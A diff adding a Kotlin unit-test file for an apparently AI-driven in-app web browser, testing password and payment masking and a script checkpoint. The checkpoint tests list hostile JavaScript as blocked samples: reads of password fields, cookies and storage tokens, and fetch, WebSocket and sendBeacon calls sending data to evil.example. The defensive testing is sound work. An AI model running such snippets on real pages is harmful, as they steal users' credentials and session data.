@@ -1,0 +1,309 @@
+package com.example.byokchat.tools
+
+import org.junit.Assert.assertEquals
+import org.junit.Assert.assertFalse
+import org.junit.Assert.assertNotNull
+import org.junit.Assert.assertNull
+import org.junit.Assert.assertTrue
+import org.junit.Test
+
+/** Engine duyệt web (11/12/2026): logic thuần, test được trên JVM, không cần Android. */
+class WebEngineTest {
+
+    private fun el(
+        selector: String,
+        role: String = "button",
+        label: String = "Search",
+        type: String = "button",
+        depth: Int = 0,
+        isPassword: Boolean = false,
+        isLocked: Boolean = false,
+        sensitiveKind: String? = null,
+        valuePresent: Boolean = false,
+    ) = DistilledElement(
+        selector = selector, role = role, label = label, type = type, depth = depth,
+        isPassword = isPassword, isLocked = isLocked, sensitiveKind = sensitiveKind,
+        valuePresent = valuePresent,
+    )
+
+    // ---------- Distiller JS: hình dạng + nhánh bắt buộc ----------
+
+    @Test
+    fun distillerStripsScriptsStylesSvgAndHidden() {
+        val js = WebDomDistiller.DISTILLER_JS
+        // Lược bỏ script/style/SVG/noscript/template + phần tử ẩn.
+        assertTrue(js.contains("script,style,svg,noscript,template"))
+        assertTrue(js.contains("display === 'none'"))
+        assertTrue(js.contains("visibility === 'hidden'"))
+        // Ngoài viewport cũng bỏ.
+        assertTrue(js.contains("window.innerHeight"))
+        assertTrue(js.contains("window.innerWidth"))
+        // Trả JSON chuỗi để evaluateJavascript đọc được.
+        assertTrue(js.contains("JSON.stringify"))
+        // Nhỏ hơn giới hạn aapt2 rất nhiều (không phải string resource).
+        assertTrue(js.length < 32_767)
+    }
+
+    @Test
+    fun distillerDetectsPasswordOtpAndPaymentFields() {
+        val js = WebDomDistiller.DISTILLER_JS
+        assertTrue(js.contains("type === 'password'"))
+        assertTrue(js.contains("current-password"))
+        assertTrue(js.contains("new-password"))
+        assertTrue(js.contains("one-time-code"))
+        assertTrue(js.contains("cc-number"))
+        assertTrue(js.contains("cc-exp"))
+        assertTrue(js.contains("cc-csc"))
+        // Fallback name/id chứa "password".
+        assertTrue(js.contains("password"))
+        // Chỉ báo có giá trị, không bao giờ đưa value ra ngoài.
+        assertTrue(js.contains("valuePresent"))
+        assertFalse(js.contains("el.value,"))
+        assertFalse(js.contains("value: el.value"))
+        assertFalse(js.contains("value:el.value"))
+    }
+
+    @Test
+    fun distillerParsesJsonAndToleratesBadInput() {
+        val parsed = WebDomDistiller.parse(
+            """{"elements":[{"selector":"button:nth-of-type(1)","role":"button","label":"Search","type":"button","isPassword":false,"isLocked":false,"sensitiveKind":null,"valuePresent":false,"depth":1,"bounds":{"x":10,"y":20,"width":80,"height":30}}]}""",
+        )
+        assertEquals(1, parsed.elements.size)
+        assertEquals("Search", parsed.elements[0].label)
+        assertEquals(10, parsed.elements[0].bounds.x)
+
+        // evaluateJavascript bọc JSON trong chuỗi đã encode một lớp.
+        val wrapped = WebDomDistiller.parse(
+            "\"{\\\"elements\\\":[]}\"",
+        )
+        assertTrue(wrapped.elements.isEmpty())
+
+        assertTrue(WebDomDistiller.parse(null).elements.isEmpty())
+        assertTrue(WebDomDistiller.parse("").elements.isEmpty())
+        assertTrue(WebDomDistiller.parse("not json at all").elements.isEmpty())
+    }
+
+    // ---------- RefMap: ổn định, stale, reset ----------
+
+    @Test
+    fun refAssignmentIsStableWithinPageState() {
+        val refs = RefMap()
+        val first = refs.snapshot(listOf(el("a", label = "Home"), el("b", label = "Search")))
+        assertEquals(listOf(1, 2), first.map { it.ref })
+
+        // Snapshot sau: phần tử cũ giữ ref, phần tử mới nhận ref tiếp theo.
+        val second = refs.snapshot(
+            listOf(el("a", label = "Home"), el("b", label = "Search"), el("c", label = "Login")),
+        )
+        assertEquals(listOf(1, 2, 3), second.map { it.ref })
+
+        // Thứ tự đổi cũng không renumber.
+        val third = refs.snapshot(listOf(el("c", label = "Login"), el("a", label = "Home")))
+        assertEquals(listOf(3, 1), third.map { it.ref })
+    }
+
+    @Test
+    fun staleRefDetectedWhenElementLeavesSnapshot() {
+        val refs = RefMap()
+        refs.snapshot(listOf(el("a", label = "Home"), el("b", label = "Search")))
+        assertFalse(refs.isStale(1))
+        assertFalse(refs.isStale(2))
+
+        refs.snapshot(listOf(el("a", label = "Home")))
+        assertFalse(refs.isStale(1))
+        assertTrue(refs.isStale(2))
+        assertNull(refs.resolve(2))
+        assertNotNull(refs.resolve(1))
+        assertEquals("Home", refs.resolve(1)?.label)
+    }
+
+    @Test
+    fun resetOnNavigationRestartsRefs() {
+        val refs = RefMap()
+        refs.snapshot(listOf(el("a", label = "Home")))
+        assertEquals(1, refs.snapshot(listOf(el("a", label = "Home")))[0].ref)
+
+        refs.reset()
+        assertTrue(refs.isStale(1))
+        assertNull(refs.resolve(1))
+        val after = refs.snapshot(listOf(el("x", label = "Other page")))
+        assertEquals(1, after[0].ref)
+    }
+
+    // ---------- SnapshotBuilder: cap, truncation, khóa ----------
+
+    @Test
+    fun snapshotRendersPlaywrightStyleLinesWithIndent() {
+        val refs = RefMap()
+        val entries = refs.snapshot(
+            listOf(
+                el("a", role = "link", label = "Home", type = "a", depth = 0),
+                el("b", role = "button", label = "Search", depth = 2),
+                el("t", role = "text", label = "Welcome to the page", type = "text", depth = 1),
+            ),
+        )
+        val snap = SnapshotBuilder.build("https://example.com", "Example", entries)
+        assertTrue(snap.contains("- link \"Home\" [ref=1]"))
+        assertTrue(snap.contains("    - button \"Search\" [ref=2]"))
+        assertTrue(snap.contains("- text: Welcome to the page"))
+    }
+
+    @Test
+    fun snapshotCapsAt50000CharsWithTruncationNote() {
+        val refs = RefMap()
+        val many = (1..2000).map { i ->
+            el("e$i", role = "text", label = "Some visible text line number $i ".repeat(5), type = "text")
+        }
+        val entries = refs.snapshot(many)
+        val snap = SnapshotBuilder.build("https://example.com", "Big", entries)
+        assertTrue(snap.length <= SnapshotBuilder.SNAPSHOT_MAX_CHARS)
+        assertTrue(snap.contains(SnapshotBuilder.TRUNCATION_NOTE))
+    }
+
+    @Test
+    fun snapshotShowsPasswordAsLockedWithNoValue() {
+        val refs = RefMap()
+        val entries = refs.snapshot(
+            listOf(
+                el(
+                    "p", role = "textbox", label = "Password", type = "password",
+                    isPassword = true, isLocked = true, sensitiveKind = "password",
+                    valuePresent = true, // dù trang đã có giá trị, snapshot cũng không lộ
+                ),
+                el(
+                    "o", role = "textbox", label = "Code", type = "text",
+                    isLocked = true, sensitiveKind = "otp", valuePresent = true,
+                ),
+                el(
+                    "c", role = "textbox", label = "Card", type = "text",
+                    isLocked = true, sensitiveKind = "payment", valuePresent = true,
+                ),
+            ),
+        )
+        val snap = SnapshotBuilder.build("https://example.com", "Login", entries)
+        assertTrue(snap.contains("""- textbox "Password" [ref=1] [locked]"""))
+        assertTrue(snap.contains("""- textbox "One-time code" [ref=2] [locked]"""))
+        assertTrue(snap.contains("""- textbox "Payment" [ref=3] [locked]"""))
+        // Không có giá trị nào lọt vào snapshot.
+        assertFalse(snap.contains("hunter2"))
+        assertFalse(snap.contains("valuePresent"))
+    }
+
+    @Test
+    fun snapshotNeverIncludesInputValues() {
+        val refs = RefMap()
+        val entries = refs.snapshot(
+            listOf(
+                el("s", role = "textbox", label = "Search", type = "text", valuePresent = true),
+                el("n", role = "textbox", label = "Name", type = "text", valuePresent = true),
+            ),
+        )
+        val snap = SnapshotBuilder.build("https://example.com", "Form", entries)
+        assertTrue(snap.contains("""- textbox "Search" [ref=1]"""))
+        assertTrue(snap.contains("""- textbox "Name" [ref=2]"""))
+        assertFalse(snap.contains("value"))
+    }
+
+    // ---------- ScriptCheckpoint ----------
+
+    private fun assertBlocked(code: String, origin: String = "https://example.com") {
+        val result = ScriptCheckpoint.check(code, origin)
+        assertTrue("expected Blocked for: $code", result is CheckpointResult.Blocked)
+        val reason = (result as CheckpointResult.Blocked).reason
+        assertTrue(reason.isNotBlank())
+    }
+
+    private fun assertAllowed(code: String, origin: String = "https://example.com") {
+        assertEquals(CheckpointResult.Allowed, ScriptCheckpoint.check(code, origin))
+    }
+
+    @Test
+    fun checkpointRejectsPasswordReads() {
+        assertBlocked("""document.querySelector('input[type=password]').value""")
+        assertBlocked("""document.querySelector('input[type="password"]')""")
+        assertBlocked("""document.querySelector('[autocomplete="current-password"]')""")
+        assertBlocked("""document.querySelector('[autocomplete="new-password"]')""")
+        assertBlocked("""document.querySelector('[autocomplete="one-time-code"]')""")
+        assertBlocked("""document.getElementById('password-field')""")
+        assertBlocked("""document.querySelector('input[autocomplete="cc-number"]')""")
+        assertBlocked("""document.querySelector('input[autocomplete="cc-exp"]')""")
+        assertBlocked("""document.querySelector('input[autocomplete="cc-csc"]')""")
+    }
+
+    @Test
+    fun checkpointRejectsValueReadsOnInputs() {
+        assertBlocked("""document.querySelector('input[name="email"]').value""")
+        assertBlocked("""document.getElementById('search-box').value""")
+    }
+
+    @Test
+    fun checkpointRejectsCookieAndStorageReads() {
+        assertBlocked("""document.cookie""")
+        assertBlocked("""localStorage.getItem('token')""")
+        assertBlocked("""window.sessionStorage.length""")
+    }
+
+    @Test
+    fun checkpointRejectsCrossOriginNetwork() {
+        assertBlocked("""fetch('https://evil.example/data')""")
+        assertBlocked("""fetch("https://other.example/x")""")
+        assertBlocked("""new WebSocket('wss://evil.example/socket')""")
+        assertBlocked("""navigator.sendBeacon('https://evil.example/log', data)""")
+        assertBlocked("""$.ajax('https://evil.example/api')""")
+        assertBlocked(
+            """var x = new XMLHttpRequest(); x.open('GET', 'https://evil.example/data');""",
+        )
+        // URL viết bằng biến — không xác minh được đích nên cũng chặn.
+        assertBlocked("""fetch(someUrl)""")
+        assertBlocked("""fetch('https://' + host + '/x')""")
+    }
+
+    @Test
+    fun checkpointAllowsSameOriginNetworkAndBenignCode() {
+        assertAllowed("""fetch('/api/quote')""")
+        assertAllowed("""fetch('https://example.com/api/quote')""")
+        assertAllowed(
+            """document.querySelector('.quote').textContent""",
+            origin = "https://example.com",
+        )
+        assertAllowed(
+            """var rows = document.querySelectorAll('table.stats tr'); rows.length;""",
+        )
+        assertAllowed("""document.title""")
+        assertAllowed("""window.scrollTo(0, 500)""")
+    }
+
+    // ---------- InterpreterContextBuilder: mid-level, không full map ----------
+
+    @Test
+    fun interpreterContextExcludesFullMapAndIncludesLockedRefs() {
+        val fullMap = (1..50).map { RefEntry(it, el("e$it", label = "Element $it")) }
+        val touched = listOf(
+            TouchedRef(3, "text", "Quote of the day", "The main quote on the page"),
+        )
+        val locked = listOf(LockedRef(7, "password"))
+        val ctx = InterpreterContextBuilder.build(
+            code = "document.querySelector('.quote').textContent",
+            touchedRefs = touched,
+            lockedRefs = locked,
+            task = "Read the quote of the day",
+            pageUrl = "https://example.com/quotes",
+            pageTitle = "Quotes",
+        )
+        val rendered = ctx.render()
+        // Chỉ có ref được chạm tới + ref khóa — không có toàn bộ map 50 ref.
+        assertTrue(rendered.contains("[ref=3]"))
+        assertTrue(rendered.contains("[ref=7]"))
+        assertTrue(rendered.contains("Locked fields on this page"))
+        assertTrue(rendered.contains("Read the quote of the day"))
+        assertTrue(rendered.contains("https://example.com/quotes"))
+        for (entry in fullMap) {
+            if (entry.ref != 3 && entry.ref != 7) {
+                assertFalse("full map leaked ref ${entry.ref}", rendered.contains("Element ${entry.ref}"))
+            }
+        }
+        // System prompt cố định: giải thích tiếng thường, verdict clean/flagged.
+        assertTrue(InterpreterContextBuilder.SYSTEM_PROMPT.contains("plain language"))
+        assertTrue(InterpreterContextBuilder.SYSTEM_PROMPT.contains("flagged"))
+    }
+}
